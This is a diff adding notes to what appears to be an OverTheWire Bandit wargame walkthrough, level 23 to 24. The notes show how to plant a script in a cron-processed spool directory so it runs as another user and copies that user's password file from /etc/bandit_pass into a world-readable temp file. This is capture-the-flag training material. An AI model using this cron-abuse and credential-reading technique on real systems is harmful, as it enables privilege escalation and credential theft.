@@ -557,4 +557,36 @@ Solution:
 2. Copy it into var/spool/bandit24
 3. Read the results after a minute 
 
+Note: Useful command mktemp -d 
+- Create a temporary dir in /tmp/
+- cd into it and use as work space 
+
+```
+# first read the system wide crontab in /etc/cron.d and the script it executes
+# note the user context is bandit24!
+cat /etc/cron.d/cronjob_bandit24
+cat /etc/cron.d/cronjob_bandit24 
+
+# create a tmp dir, the script and grant all relevant permissions
+mktemp -d 
+cd /tmp/tmp.___
+nano bandit24_pass.sh
+touch password
+chmod 777 bandit24_pass.sh
+chmod 777 password
+chmod 777 /tmp/tmp.___
+
+# copy the script into bandit24's /var/spool/ wait a minute and read password
+cp bandit24_pass.sh /var/spool/bandit24/foo
+cat password
+```
+
+bandit24_pass.sh Script:
+```
+#!/bin/bash
+cat /etc/bandit_pass/bandit24 > /tmp/tmp.___/password
+```
+
+### <ins>Level 24:</ins>
+
 
